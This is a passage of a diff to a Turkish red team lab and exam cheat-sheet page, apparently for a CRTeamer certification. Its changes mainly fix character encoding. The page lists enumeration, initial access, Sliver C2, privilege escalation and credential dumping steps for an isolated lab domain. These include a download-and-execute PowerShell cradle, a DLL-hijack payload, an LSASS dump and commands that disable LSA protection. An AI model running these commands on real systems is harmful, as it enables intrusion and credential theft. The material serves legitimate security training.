@@ -358,29 +358,29 @@
 </head>
 <body>
 <header>
-  <div class="header-eyebrow">// ybserin â€” CRTeamer Lab &amp; Exam Methodology</div>
-  <h1>CRTeamer Lab <span>Methodology</span></h1>
+  <div class="header-eyebrow">// ybserin - CRTeamer Lab ve Sınav Metodolojisi</div>
+  <h1>CRTeamer Lab <span>Metodoloji</span></h1>
   <div class="header-meta">
-    <div>Lab: <span>Advanced Lab v3 / v5</span></div>
-    <div>Format: <span>Offline â€” AI Yok</span></div>
+    <div>Lab: <span>Kali v4, WinServer v3, Win11 v5</span></div>
+    <div>Format: <span>Offline, AI yok</span></div>
     <div>Kategoriler: <span>12</span></div>
-    <div>AmaÃ§: <span>5 Saatlik SÄ±nav ProvasÄ±</span></div>
+    <div>Amaç: <span>5 saatlik sınav provası</span></div>
   </div>
 </header>
 
 <nav>
-  <a href="#masterflow">ğŸ§­ Master Flow</a>
-  <a href="#enum">ğŸ” Enum</a>
-  <a href="#initial">ğŸšª Initial/C2</a>
-  <a href="#privesc">ğŸªœ Privesc</a>
-  <a href="#creds">ğŸ”‘ Creds</a>
-  <a href="#ad">ğŸ° AD/ACL</a>
-  <a href="#kerb">ğŸ« Kerb/Deleg</a>
-  <a href="#adcs">ğŸ“œ ADCS</a>
-  <a href="#lateral">ğŸ“¡ Lateral/Pivot</a>
-  <a href="#psdef">âš™ï¸ PS/Defense</a>
-  <a href="#exam">â±ï¸ SÄ±nav GÃ¼nÃ¼</a>
-  <a href="#labmap">ğŸ—ºï¸ Lab Map</a>
+  <a href="#masterflow">🧭 Sınav akışı</a>
+  <a href="#enum">🔎 Enum</a>
+  <a href="#initial">🚪 Initial/C2</a>
+  <a href="#privesc">🪜 Privesc</a>
+  <a href="#creds">🔑 Creds</a>
+  <a href="#ad">🏰 AD/ACL</a>
+  <a href="#kerb">🎫 Kerb/Deleg</a>
+  <a href="#adcs">📜 ADCS</a>
+  <a href="#lateral">📡 Lateral/Pivot</a>
+  <a href="#psdef">⚙️ PS/Defense</a>
+  <a href="#exam">⏱️ Sınav Günü</a>
+  <a href="#labmap">🗺️ Lab Map</a>
 </nav>
 
 <main>
@@ -388,22 +388,22 @@
 <!-- MASTER FLOW -->
 <div class="section" id="masterflow">
   <div class="section-header">
-    <div class="section-icon">ğŸ§­</div>
+    <div class="section-icon">🧭</div>
     <div>
-      <span class="section-tag">00 â€” Field Decision Tree</span>
-      <h2>Master Flow â€” 5 Saatlik SaldÄ±rÄ± DÃ¶ngÃ¼sÃ¼</h2>
+      <span class="section-tag">00 - Karar ağacı</span>
+      <h2>Sınav akışı: 5 saatlik saldırı döngüsü</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">FLOW-0</span> Ana Operasyon AkÄ±ÅŸÄ±</div>
+    <div class="card-title"><span class="badge">FLOW-0</span> Ana Operasyon Akışı</div>
     <div class="flow-grid">
-      <div class="flow-step"><b>0. Foothold</b><br>BaÅŸlangÄ±Ã§ kullanÄ±cÄ±sÄ±: host + aÄŸ + domain haritasÄ±; savunmalar (SRP, Defender, RunAsPPL) ve yazÄ±labilir noktalar.</div>
-      <div class="flow-step"><b>1. Local Privesc</b><br>Servis/gÃ¶rev/DLL/token yÃ¼zeyleri â†’ SYSTEM/Admin â†’ dosya ve credential eriÅŸimi.</div>
-      <div class="flow-step if"><b>2. Credential var mÄ±?</b><br>SAM/LSASS/cache/DPAPI/ticket. Varsa doÄŸrula, yoksa AD enum ve yetki arayÄ±ÅŸÄ±na geÃ§.</div>
+      <div class="flow-step"><b>0. Foothold</b><br>Başlangıç kullanıcısıyla host, ağ ve domain haritasını çıkar. SRP, Defender ve RunAsPPL durumuna bak. Yazılabilir noktaları ara.</div>
+      <div class="flow-step"><b>1. Local Privesc</b><br>Servis/görev/DLL/token yüzeyleri → SYSTEM/Admin → dosya ve credential erişimi.</div>
+      <div class="flow-step if"><b>2. Credential var mı?</b><br>SAM/LSASS/cache/DPAPI/ticket. Varsa doğrula, yoksa AD enum ve yetki arayışına geç.</div>
       <div class="flow-step"><b>3. AD Enum</b><br>SPN, preauth, ACL, delegation, ADCS, GPO, trust; BloodHound/PowerView/LDAP.</div>
-      <div class="flow-step win"><b>4. Yol SeÃ§</b><br>En kÄ±sa verifiable zinciri seÃ§: Kerberoast / ACL / ADCS / delegation / DCSync.</div>
-      <div class="flow-step warn"><b>5. KanÄ±t &amp; Rapor</b><br>Komut + Ã§Ä±ktÄ± + etki + dÃ¼zeltme. SÃ¼re bitmeden 30 dk rapor iÃ§in ayÄ±r.</div>
+      <div class="flow-step win"><b>4. Yol Seç</b><br>En kısa verifiable zinciri seç: Kerberoast / ACL / ADCS / delegation / DCSync.</div>
+      <div class="flow-step warn"><b>5. Kanıt &amp; Rapor</b><br>Komut + çıktı + etki + düzeltme. Süre bitmeden 30 dk rapor için ayır.</div>
     </div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Zaman kutusu (5 saat)</div>
@@ -412,44 +412,44 @@
 01:30-02:30  Credential + AD enum
 02:30-03:30  Attack path (Kerberos/ACL/ADCS)
 03:30-04:30  Domain/DA + lateral + F3/F4
-04:30-05:00  Rapor, kanÄ±t dÃ¼zeni, temizlik</pre>
+04:30-05:00  Rapor, kanıt düzeni, temizlik</pre>
     </div>
-    <div class="mini-note">15 dakika kuralÄ±: aynÄ± hipotezde 15 dk ilerleme yoksa not al, baÅŸka yola geÃ§. TakÄ±ldÄ±ÄŸÄ±n yeri not etmek zaman kaybÄ± deÄŸil, doÄŸru karardÄ±r.</div>
+    <div class="mini-note">15 dakika kuralı: aynı hipotezde 15 dk ilerleme yoksa not al, başka yola geç. Takıldığın yeri not etmek zaman kaybı değil, doğru karardır.</div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">FLOW-1</span> GÃ¶rdÃ¼ÄŸÃ¼n Åey â†’ Ä°lk DeneyeceÄŸin Yol</div>
+    <div class="card-title"><span class="badge">FLOW-1</span> Gördüğün Şey → İlk Deneyeceğin Yol</div>
     <table class="decision-table">
-      <tr><th>GÃ¶zlem</th><th>Ä°lk Aksiyon</th><th>AraÃ§ / Not</th></tr>
-      <tr><td>KullanÄ±cÄ±-yazÄ±labilir servis dizini</td><td>Binary deÄŸiÅŸtir, servisi baÅŸlat / tetikle</td><td>sc qc, icacls, Get-Service, Get-ScheduledTask</td></tr>
-      <tr><td>ZayÄ±f servis DACL</td><td>sc config binPath / servis baÅŸlat</td><td>sc sdshow, sc config, sc start</td></tr>
-      <tr><td>TÄ±rnaksÄ±z ImagePath + yazÄ±labilir prefix</td><td>Prefix exe bÄ±rak, servisi Ã§alÄ±ÅŸtÄ±r</td><td>sc qc Ã§Ä±ktÄ±sÄ±, icacls</td></tr>
-      <tr><td>SYSTEM gÃ¶revi + yazÄ±labilir script/DLL</td><td>Kod/payload koy, tetiklenmesini bekle</td><td>Get-ScheduledTask, Task Scheduler</td></tr>
-      <tr><td>SPN'li kullanÄ±cÄ±</td><td>Kerberoast â†’ hashcat 13100</td><td>GetUserSPNs.py / Rubeus</td></tr>
-      <tr><td>Preauth kapalÄ± kullanÄ±cÄ±</td><td>AS-REP â†’ hashcat 18200</td><td>GetNPUsers.py / Rubeus</td></tr>
-      <tr><td>GenericAll / WriteDACL / ForceChangePassword</td><td>Parola sÄ±fÄ±rla / hak ekle / DCSync</td><td>PowerView, BloodHound, AD module</td></tr>
-      <tr><td>Constrained / RBCD</td><td>S4U2Self + S4U2Proxy â†’ hedef SPN</td><td>getST.py / Rubeus</td></tr>
-      <tr><td>ADCS ÅŸablon / Web Enrollment</td><td>certipy find â†’ ESC â†’ sertifika</td><td>certipy-ad, Certify.exe</td></tr>
-      <tr><td>Segment / kapalÄ± port</td><td>Dual-homed host Ã¼zerinden pivot</td><td>Chisel, SOCKS5, port-forward</td></tr>
-      <tr><td>DCSync / DA</td><td>secretsdump â†’ hash/ticket â†’ lateral</td><td>impacket, Rubeus</td></tr>
+      <tr><th>Gözlem</th><th>İlk Aksiyon</th><th>Araç / Not</th></tr>
+      <tr><td>Kullanıcı-yazılabilir servis dizini</td><td>Binary değiştir, servisi başlat / tetikle</td><td>sc qc, icacls, Get-Service, Get-ScheduledTask</td></tr>
+      <tr><td>Zayıf servis DACL</td><td>sc config binPath / servis başlat</td><td>sc sdshow, sc config, sc start</td></tr>
+      <tr><td>Tırnaksız ImagePath + yazılabilir prefix</td><td>Prefix exe bırak, servisi çalıştır</td><td>sc qc çıktısı, icacls</td></tr>
+      <tr><td>SYSTEM görevi + yazılabilir script/DLL</td><td>Kod/payload koy, tetiklenmesini bekle</td><td>Get-ScheduledTask, Task Scheduler</td></tr>
+      <tr><td>SPN'li kullanıcı</td><td>Kerberoast → hashcat 13100</td><td>GetUserSPNs.py / Rubeus</td></tr>
+      <tr><td>Preauth kapalı kullanıcı</td><td>AS-REP → hashcat 18200</td><td>GetNPUsers.py / Rubeus</td></tr>
+      <tr><td>GenericAll / WriteDACL / ForceChangePassword</td><td>Parola sıfırla / hak ekle / DCSync</td><td>PowerView, BloodHound, AD module</td></tr>
+      <tr><td>Constrained / RBCD</td><td>S4U2Self + S4U2Proxy → hedef SPN</td><td>getST.py / Rubeus</td></tr>
+      <tr><td>ADCS şablon / Web Enrollment</td><td>certipy find → ESC → sertifika</td><td>certipy-ad, Certify.exe</td></tr>
+      <tr><td>Segment / kapalı port</td><td>Dual-homed host üzerinden pivot</td><td>Chisel, SOCKS5, port-forward</td></tr>
+      <tr><td>DCSync / DA</td><td>secretsdump → hash/ticket → lateral</td><td>impacket, Rubeus</td></tr>
     </table>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">FIELD-0</span> Not &amp; KanÄ±t StandardÄ±</div>
+    <div class="card-title"><span class="badge">FIELD-0</span> Not &amp; Kanıt Standardı</div>
     <div class="tool-block">
-      <div class="tool-label secondary"><span class="tool-dot"></span>Not ÅŸablonu</div>
+      <div class="tool-label secondary"><span class="tool-dot"></span>Not şablonu</div>
       <pre>[Saat] Hedef: ...
-AmaÃ§: ... elde etmek
+Amaç: ... elde etmek
 Komut: ...
-Ã‡Ä±ktÄ± (Ã¶zet): ...
-SonuÃ§: baÅŸarÄ±lÄ± / baÅŸarÄ±sÄ±z / kÄ±smi
-KanÄ±t: evidence/YYYYMMDD_NN_aciklama.txt|png
-Sonraki adÄ±m: ...</pre>
+Çıktı (özet): ...
+Sonuç: başarılı / başarısız / kısmi
+Kanıt: evidence/YYYYMMDD_NN_aciklama.txt|png
+Sonraki adım: ...</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Her bÃ¼yÃ¼k adÄ±mda shell geÃ§miÅŸini deÄŸil, anlamlÄ± kanÄ±tÄ± kaydet. Raporun sonunda "hangi komut hangi Ã§Ä±ktÄ±yÄ± Ã¼retti" sorusu tek bakÄ±ÅŸta cevaplanabilmeli.</p>
+      <div class="protip-label">Not</div>
+      <p>Her büyük adımda shell geçmişini değil, anlamlı kanıtı kaydet. Raporun sonunda "hangi komut hangi çıktıyı üretti" sorusu tek bakışta cevaplanabilmeli.</p>
     </div>
   </div>
 </div>
@@ -457,10 +457,10 @@ Sonraki adÄ±m: ...</pre>
 <!-- ENUM -->
 <div class="section" id="enum">
   <div class="section-header">
-    <div class="section-icon">ğŸ”</div>
+    <div class="section-icon">🔎</div>
     <div>
-      <span class="section-tag">01 â€” Enumeration &amp; Reconnaissance</span>
-      <h2>Host, AÄŸ ve Domain KeÅŸfi</h2>
+      <span class="section-tag">01 - Enum</span>
+      <h2>Host, Ağ ve Domain Keşfi</h2>
     </div>
   </div>
 
@@ -485,7 +485,7 @@ Get-MpComputerStatus | Select RealTimeProtectionEnabled,BehaviorMonitorEnabled,A
 Get-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa' -Name RunAsPPL</pre>
     </div>
     <div class="tool-block">
-      <div class="tool-label secondary"><span class="tool-dot"></span>Dosya, servis, ACL avÄ±</div>
+      <div class="tool-label secondary"><span class="tool-dot"></span>Dosya, servis, ACL avı</div>
       <pre>Get-ChildItem C:\ -Directory -Force | Select Name
 Get-ChildItem 'C:\ProgramData','C:\Temp','C:\Users\Public' -Force
 icacls 'C:\ProgramData\*'
@@ -494,11 +494,11 @@ sc.exe sdshow <service>
 Get-ChildItem 'C:\ProgramData\*' -Recurse -Include *.ps1,*.exe,*.dll -ErrorAction SilentlyContinue
 Get-ChildItem 'C:\Shares' -Recurse -ErrorAction SilentlyContinue</pre>
     </div>
-    <div class="mini-note">Ã–nce yazÄ±labilir yer + Ã§alÄ±ÅŸan ayrÄ±calÄ±klÄ± sÃ¼reÃ§ kesiÅŸimine bak. Sadece "klasÃ¶r yazÄ±labilir" demek yetmez; oradan Ã§alÄ±ÅŸan servis/gÃ¶rev olmalÄ±.</div>
+    <div class="mini-note">Önce yazılabilir yer + çalışan ayrıcalıklı süreç kesişimine bak. Sadece "klasör yazılabilir" demek yetmez; oradan çalışan servis/görev olmalı.</div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">ENUM-2</span> AÄŸ ve AD Enum (Kali)</div>
+    <div class="card-title"><span class="badge">ENUM-2</span> Kali'den ağ ve AD enum</div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>nxc / impacket / LDAP</div>
       <pre>nxc smb 10.0.2.4 -u test.user -p 'Password123!' -d LAB --shares --users --groups
@@ -511,23 +511,23 @@ nxc ldap 10.0.2.4 -u test.user -p 'Password123!' -d LAB --bloodhound --collectio
     </div>
     <div class="tool-block">
       <div class="tool-label secondary"><span class="tool-dot"></span>Not</div>
-      <pre># LDAP signing zorunluysa dÃ¼z ldapsearch basit bind hata verir:
+      <pre># LDAP signing zorunluysa düz ldapsearch basit bind hata verir:
 #   Strong(er) authentication required
-# -> nxc / impacket / LDAPS (-use-ldaps veya uygun araÃ§) kullan.
+# -> nxc / impacket / LDAPS (-use-ldaps veya uygun araç) kullan.
 
-# Windows tarafÄ±nda toplayÄ±cÄ±lar:
+# Windows tarafında toplayıcılar:
 # http://files.lab.local/tools/SharpHound.exe
 # http://files.lab.local/tools/PowerView.ps1
 # http://files.lab.local/tools/Seatbelt.exe</pre>
     </div>
     <table class="decision-table">
-      <tr><th>Bulgu</th><th>BakÄ±lacak Yer</th></tr>
+      <tr><th>Bulgu</th><th>Bakılacak Yer</th></tr>
       <tr><td>SPN / Kerberoast</td><td>GetUserSPNs, Rubeus kerberoast, setspn -L</td></tr>
-      <tr><td>Preauth kapalÄ±</td><td>GetNPUsers, Rubeus asreproast, DoesNotRequirePreAuth</td></tr>
+      <tr><td>Preauth kapalı</td><td>GetNPUsers, Rubeus asreproast, DoesNotRequirePreAuth</td></tr>
       <tr><td>ACL</td><td>BloodHound edges, dsacls, PowerView Get-DomainObjectAcl</td></tr>
       <tr><td>Delegation</td><td>msDS-AllowedToDelegateTo, msDS-AllowedToActOnBehalfOfOtherIdentity</td></tr>
       <tr><td>ADCS</td><td>certipy find, Certify.exe find /vulnerable</td></tr>
-      <tr><td>PaylaÅŸÄ±mlar</td><td>nxc --shares, smbclient, Get-SmbShare, NetShareEnum</td></tr>
+      <tr><td>Paylaşımlar</td><td>nxc --shares, smbclient, Get-SmbShare, NetShareEnum</td></tr>
     </table>
   </div>
 </div>
@@ -535,32 +535,32 @@ nxc ldap 10.0.2.4 -u test.user -p 'Password123!' -d LAB --bloodhound --collectio
 <!-- INITIAL / C2 -->
 <div class="section" id="initial">
   <div class="section-header">
-    <div class="section-icon">ğŸšª</div>
+    <div class="section-icon">🚪</div>
     <div>
-      <span class="section-tag">02 â€” Initial Access &amp; C2 Infrastructure</span>
-      <h2>Ä°lk EriÅŸim, Payload ve C2</h2>
+      <span class="section-tag">02 - Initial access ve C2</span>
+      <h2>İlk Erişim, Payload ve C2</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">INIT-1</span> Teslimat YÃ¶ntemleri &amp; Payload</div>
+    <div class="card-title"><span class="badge">INIT-1</span> Teslimat Yöntemleri &amp; Payload</div>
     <table class="decision-table">
-      <tr><th>YÃ¶ntem</th><th>KullanÄ±m</th><th>Not</th></tr>
+      <tr><th>Yöntem</th><th>Kullanım</th><th>Not</th></tr>
       <tr><td>LNK</td><td>PowerShell cradle / Sliver stager</td><td>Hedef: PowerShell.exe (System32, allowlist)</td></tr>
-      <tr><td>HTA</td><td>mshta.exe ile VBScript/JScript</td><td>SRP/Defender engelleyebilir; bypass pratiÄŸi</td></tr>
-      <tr><td>ISO/IMG</td><td>MotW atlatma + LNK/EXE</td><td>Mark-of-the-Web kaldÄ±rma etkisi</td></tr>
+      <tr><td>HTA</td><td>mshta.exe ile VBScript/JScript</td><td>SRP/Defender engelleyebilir; bypass pratiği</td></tr>
+      <tr><td>ISO/IMG</td><td>MotW atlatma + LNK/EXE</td><td>Mark-of-the-Web kaldırma etkisi</td></tr>
       <tr><td>Signed binary</td><td>LOLBin: mshta, rundll32, regsvr32, installutil, msbuild</td><td>System32 allowlist'i</td></tr>
       <tr><td>Web portal / staging</td><td>files.lab.local, portal.lab.local</td><td>HTTP indirme / phishing landing</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label primary"><span class="tool-dot"></span>Ã–rnek teslimat</div>
-      <pre># LNK hedefi Ã¶rneÄŸi (hedefte test):
+      <div class="tool-label primary"><span class="tool-dot"></span>Örnek teslimat</div>
+      <pre># LNK hedefi örneği (hedefte test):
 powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing http://files.lab.local/lnk-test.ps1 | iex"
 
 # HTA test:
 mshta \\10.0.2.4\LabShare\Onboarding\Onboarding_Form.hta
 
-# Staging Ã¼zerinden araÃ§ indirme:
+# Staging üzerinden araç indirme:
 iwr http://files.lab.local/tools/Rubeus.exe -OutFile C:\Temp\Rubeus.exe
 iwr http://files.lab.local/tools/SharpHound.exe -OutFile C:\Temp\SharpHound.exe</pre>
     </div>
@@ -570,11 +570,11 @@ iwr http://files.lab.local/tools/SharpHound.exe -OutFile C:\Temp\SharpHound.exe<
     <div class="card-title"><span class="badge">C2-1</span> Sliver C2 + Nginx Redirector</div>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Listener + implant</div>
-      <pre># Kali'de Sliver console (systemd sliver.service zaten aÃ§Ä±k)
+      <pre># Kali'de Sliver console (systemd sliver.service zaten açık)
 tmux new -s sliver-console
 sliver --config ~/.sliver-client/configs/ybserin_127.0.0.1.cfg console
 
-# Console iÃ§i:
+# Console içi:
 https --lhost 127.0.0.1 --lport 8443 --domain c2.lab.local
 generate --http c2.lab.local:443 --os windows --arch amd64 --save /tmp/sliver_test.exe
 implants
@@ -582,13 +582,13 @@ sessions</pre>
     </div>
     <div class="flow-grid">
       <div class="flow-step"><b>Listener</b><br>Sliver HTTPS 127.0.0.1:8443, CN c2.lab.local</div>
-      <div class="flow-step"><b>Redirector</b><br>Nginx stream SNI 443 â†’ c2.lab.local iÃ§in 8443</div>
-      <div class="flow-step"><b>Staging</b><br>files.lab.local/tools â†’ payload/araÃ§ daÄŸÄ±tÄ±mÄ±</div>
-      <div class="flow-step win"><b>DoÄŸrulama</b><br>Ä°mplant Ã§alÄ±ÅŸtÄ±r, `implants` listesinde oturum gÃ¶r</div>
+      <div class="flow-step"><b>Redirector</b><br>Nginx stream SNI 443 → c2.lab.local için 8443</div>
+      <div class="flow-step"><b>Staging</b><br>files.lab.local/tools → payload/araç dağıtımı</div>
+      <div class="flow-step win"><b>Doğrulama</b><br>İmplant çalıştır, `implants` listesinde oturum gör</div>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Sliver v1.7.9'da eski `--https` yoktur; `generate --http` kullanÄ±lÄ±r. Derleme 3-4 dakika sÃ¼rebilir; bu sÄ±rada baÅŸka enum adÄ±mÄ±na geÃ§.</p>
+      <div class="protip-label">Not</div>
+      <p>Sliver v1.7.9'da eski `--https` yok, `generate --http` kullan. Derleme 3-4 dakika sürebilir, bu sırada başka enum adımına geç.</p>
     </div>
   </div>
 </div>
@@ -596,24 +596,24 @@ sessions</pre>
 <!-- PRIVESC -->
 <div class="section" id="privesc">
   <div class="section-header">
-    <div class="section-icon">ğŸªœ</div>
+    <div class="section-icon">🪜</div>
     <div>
-      <span class="section-tag">03 â€” Windows Privilege Escalation</span>
-      <h2>Windows Yetki YÃ¼kseltme Metodolojisi</h2>
+      <span class="section-tag">03 - Windows privesc</span>
+      <h2>Windows Yetki Yükseltme Metodolojisi</h2>
     </div>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">PRIV-1</span> HÄ±zlÄ± Kontrol Listesi</div>
+    <div class="card-title"><span class="badge">PRIV-1</span> Hızlı Kontrol Listesi</div>
     <div class="tool-block">
-      <div class="tool-label primary"><span class="tool-dot"></span>SÄ±rayla kontrol</div>
+      <div class="tool-label primary"><span class="tool-dot"></span>Sırayla kontrol</div>
       <pre>whoami /priv                       # SeImpersonate, SeAssignPrimaryToken, SeBackup, SeDebug, SeTakeOwnership
 whoami /groups                     # Administrators? Backup Operators? Remote Management?
-icacls <servicedir>                # Authenticated Users / kullanÄ±cÄ± yazabiliyor mu?
-sc.exe qc <service>                # ImagePath tÄ±rnaklÄ± mÄ±? START_TYPE? SERVICE_START_NAME?
+icacls <servicedir>                # Authenticated Users / kullanıcı yazabiliyor mu?
+sc.exe qc <service>                # ImagePath tırnaklı mı? START_TYPE? SERVICE_START_NAME?
 sc.exe sdshow <service>            # SERVICE_CHANGE_CONFIG / START yetkileri
 Get-ScheduledTask | fl TaskName,Principal,Actions
-icacls <task-script-or-dir>         # SYSTEM gÃ¶revinin Ã§alÄ±ÅŸtÄ±rdÄ±ÄŸÄ± yazÄ±labilir dosya/dizin
+icacls <task-script-or-dir>         # SYSTEM görevinin çalıştırdığı yazılabilir dosya/dizin
 Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer' -EA SilentlyContinue
 Get-ChildItem 'C:\Program Files','C:\Program Files (x86)' -Directory | icacls
 Get-ChildItem 'C:\Windows\Temp','C:\Users\Public' -Force</pre>
@@ -621,21 +621,21 @@ Get-ChildItem 'C:\Windows\Temp','C:\Users\Public' -Force</pre>
   </div>
 
   <div class="card">
-    <div class="card-title"><span class="badge">PRIV-2</span> Bulgu â†’ Privesc Yolu</div>
+    <div class="card-title"><span class="badge">PRIV-2</span> Bulgu → Privesc Yolu</div>
     <table class="decision-table">
-      <tr><th>Bulgu</th><th>Yol</th><th>Anahtar adÄ±m</th></tr>
-      <tr><td>YazÄ±labilir servis dizini</td><td>Binary replacement</td><td>Payload'Ä± svc.exe yap, servisi baÅŸlat / reboot</td></tr>
-      <tr><td>Servis DACL zayÄ±f</td><td>Service config abuse</td><td>sc config binPath= payload; sc start</td></tr>
-      <tr><td>Unquoted ImagePath</td><td>Path hijack</td><td>BoÅŸluktan Ã¶nceki prefix exe'yi yazÄ±labilir dizine koy</td></tr>
-      <tr><td>SYSTEM scheduled task + yazÄ±labilir script</td><td>Task abuse</td><td>Script'i payload ile deÄŸiÅŸtir; tetiklenmeyi bekle</td></tr>
-      <tr><td>SYSTEM task + yazÄ±labilir CWD/DLL</td><td>DLL hijack</td><td>Native helper.dll bÄ±rak; LoadLibrary'yi bekle</td></tr>
+      <tr><th>Bulgu</th><th>Yol</th><th>Anahtar adım</th></tr>
+      <tr><td>Yazılabilir servis dizini</td><td>Binary replacement</td><td>Payload'ı svc.exe yap, servisi başlat / reboot</td></tr>
+      <tr><td>Servis DACL zayıf</td><td>Service config abuse</td><td>sc config binPath= payload; sc start</td></tr>
+      <tr><td>Unquoted ImagePath</td><td>Path hijack</td><td>Boşluktan önceki prefix exe'yi yazılabilir dizine koy</td></tr>
+      <tr><td>SYSTEM scheduled task + yazılabilir script</td><td>Task abuse</td><td>Script'i payload ile değiştir; tetiklenmeyi bekle</td></tr>
+      <tr><td>SYSTEM task + yazılabilir CWD/DLL</td><td>DLL hijack</td><td>Native helper.dll bırak; LoadLibrary'yi bekle</td></tr>
       <tr><td>SeImpersonatePrivilege</td><td>Token impersonation</td><td>PrintSpoofer / GodPotato / custom named pipe exploit</td></tr>
-      <tr><td>AlwaysInstallElevated</td><td>MSI abuse</td><td>msiexec /i payload.msi (HKLM+HKCU ikisi de 1 olmalÄ±)</td></tr>
+      <tr><td>AlwaysInstallElevated</td><td>MSI abuse</td><td>msiexec /i payload.msi (HKLM+HKCU ikisi de 1 olmalı)</td></tr>
       <tr><td>SeBackup/SeRestore</td><td>Registry/SAM dump</td><td>reg save HKLM\SAM/SYSTEM; secretsdump</td></tr>
-      <tr><td>YazÄ±labilir administrator script</td><td>Service/task hijack</td><td>YazÄ±labilir her Ã§alÄ±ÅŸtÄ±rÄ±lan dosyayÄ± kontrol et</td></tr>
+      <tr><td>Yazılabilir administrator script</td><td>Service/task hijack</td><td>Yazılabilir her çalıştırılan dosyayı kontrol et</td></tr>
     </table>
     <div class="tool-block">
-      <div class="tool-label secondary"><span class="tool-dot"></span>DLL / payload Ã¶rneÄŸi (Kali mingw)</div>
+      <div class="tool-label secondary"><span class="tool-dot"></span>Kali'de mingw ile DLL</div>
       <pre>cat &gt; helper.c &lt;&lt;'EOF'
 #include &lt;windows.h&gt;
 BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID x) {
@@ -648,8 +648,8 @@ EOF
 x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
     </div>
     <div class="protip">
-      <div class="protip-label">Pro Tip</div>
-      <p>Payload'Ä±n gerÃ§ekten hangi kullanÄ±cÄ±yla Ã§alÄ±ÅŸtÄ±ÄŸÄ±nÄ± doÄŸrula (`whoami` Ã§Ä±ktÄ±sÄ±nÄ± dosyaya yaz). Sadece dosyanÄ±n oluÅŸmasÄ± "SYSTEM oldu" demek deÄŸildir; dosya sahibini/Ã§Ä±ktÄ±yÄ± kontrol et.</p>
+      <div class="protip-label">Not</div>
+      <p>Payload'ın hangi kullanıcıyla çalıştığını `whoami` çıktısını dosyaya yazıp kontrol et. Dosyanın oluşması tek başına SYSTEM olduğunu göstermez; dosya sahibine ve çıktıya bak.</p>
     </div>
   </div>
 </div>
@@ -657,9 +657,9 @@ x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
 <!-- CREDS -->
 <div class="section" id="creds">
   <div class="section-header">
-    <div class="section-icon">ğŸ”‘</div>
+    <div class="section-icon">🔑</div>
     <div>
-      <span class="section-tag">04 â€” Credential Access &amp; Replay</span>
+      <span class="section-tag">04 - Credential</span>
       <h2>Kimlik Bilgisi Toplama ve Kullanma</h2>
     </div>
   </div>
@@ -667,13 +667,13 @@ x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
   <div class="card">
     <div class="card-title"><span class="badge">CRED-1</span> Kaynaklar ve Komutlar</div>
     <table class="decision-table">
-      <tr><th>Kaynak</th><th>YaklaÅŸÄ±m</th><th>Not</th></tr>
-      <tr><td>SAM + SYSTEM</td><td>reg save / secretsdump LOCAL</td><td>Yerel kullanÄ±cÄ± NTLM hash'leri (hashcat -m 1000)</td></tr>
+      <tr><th>Kaynak</th><th>Yaklaşım</th><th>Not</th></tr>
+      <tr><td>SAM + SYSTEM</td><td>reg save / secretsdump LOCAL</td><td>Yerel kullanıcı NTLM hash'leri (hashcat -m 1000)</td></tr>
       <tr><td>SECURITY hive</td><td>secretsdump -security</td><td>LSA secrets, cached domain credentials (DCC2 -m 2100)</td></tr>
-      <tr><td>LSASS</td><td>MiniDump / Mimikatz</td><td>RunAsPPL=1/2 varsa engellenir â†’ bypass / RunAsPPL=0</td></tr>
-      <tr><td>DPAPI / vault</td><td>cmdkey, vaultcmd, Mimikatz dpapi</td><td>KullanÄ±cÄ± oturumunda Ã§alÄ±ÅŸtÄ±r</td></tr>
+      <tr><td>LSASS</td><td>MiniDump / Mimikatz</td><td>RunAsPPL=1/2 varsa engellenir → bypass / RunAsPPL=0</td></tr>
+      <tr><td>DPAPI / vault</td><td>cmdkey, vaultcmd, Mimikatz dpapi</td><td>Kullanıcı oturumunda çalıştır</td></tr>
       <tr><td>Kerberos tickets</td><td>klist, Rubeus triage, Mimikatz sekurlsa::tickets</td><td>PTT / Overpass-the-Hash</td></tr>
-      <tr><td>TarayÄ±cÄ± / dosyalar</td><td>credential dosyalarÄ±, yapÄ±landÄ±rmalar, notlar</td><td>Dosya sistemi ara; paylaÅŸÄ±mlarÄ± unutma</td></tr>
+      <tr><td>Tarayıcı / dosyalar</td><td>credential dosyaları, yapılandırmalar, notlar</td><td>Dosya sistemi ara; paylaşımları unutma</td></tr>
     </table>
     <div class="tool-block">
       <div class="tool-label primary"><span class="tool-dot"></span>Registry dump &amp; LSASS</div>
@@ -683,10 +683,10 @@ reg save HKLM\SYSTEM C:\Temp\SYSTEM /y
 reg save HKLM\SECURITY C:\Temp\SECURITY /y
 impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
 
-# LSASS dump (RunAsPPL kapalÄ±ysa)
+# LSASS dump (RunAsPPL kapalıysa)
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass_pid> C:\Temp\lsass.dmp full
 
-# RunAsPPL durumu / geÃ§ici kapatma:
+# RunAsPPL durumu / geçici kapatma:
 reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f
 shutdown /r /t 0</pre>
@@ -697,24 +697,24 @@ shutdown /r /t 0</pre>
 <!-- AD / ACL -->
 <div class="section" id="ad">
   <div class="section-header">
